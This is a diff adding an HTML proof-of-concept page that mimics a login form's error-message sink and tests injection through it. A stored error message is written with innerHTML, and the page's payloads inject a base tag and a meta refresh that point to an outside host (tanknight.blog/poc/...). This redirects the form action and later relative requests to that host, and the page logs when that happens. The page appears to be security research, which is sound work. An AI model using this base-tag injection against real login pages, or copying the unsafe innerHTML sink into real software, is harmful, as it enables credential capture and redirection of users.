@@ -1,0 +1,21 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset=utf-8><title>sink copy (own page)</title>
+<p>Own copy of a sink. First answer is a constant (stands for the stored message). Later answers come from the page's own relative request.</p>
+<form id="loginForm" action="local" method="post" onsubmit="event.preventDefault()">
+<div class="notification is-danger hide" id="error-msg"><span id="error-msg-from-server"></span><a target="_blank" href="#" id="error-link-from-server"></a></div>
+<input type="hidden" name="oidc_client" id="oidc_client" value="">
+</form><pre id=o></pre>
+<script>
+var n=0,log=s=>{o.textContent+=s+'\n';document.documentElement.setAttribute('data-log',o.textContent)};
+var STORED={base:'<base href="https://tanknight.blog/poc/p/5cnvb9cfci/">',
+meta:'<base href="https://tanknight.blog/poc/p/5cnvb9cfci/"><meta http-equiv="refresh" content="2;url=https://tanknight.blog/poc/p/sjgr52hs5g/back.html">'};
+window.onpageshow=function(e){n++;log('pageshow '+n+' persisted='+e.persisted+' baseURI='+document.baseURI);
+var init=new XMLHttpRequest();init.open('GET',n==1?location.pathname:'init.json',true);init.send();
+init.onload=function(){try{
+var t=n==1?JSON.stringify({error:{message:STORED[location.hash.slice(1)||'base']}}):this.responseText;
+log('answer from '+this.responseURL);
+var jsonResult=JSON.parse(t);
+if(jsonResult.redirect){location.href=jsonResult.redirect}
+if(jsonResult.error){document.getElementById('error-msg').className='notification is-danger';document.getElementById('error-msg-from-server').innerHTML=jsonResult.error.message;log('sink written, baseURI='+document.baseURI+' formAction='+loginForm.action)}
+}catch(x){log(x)}}}
+</script>
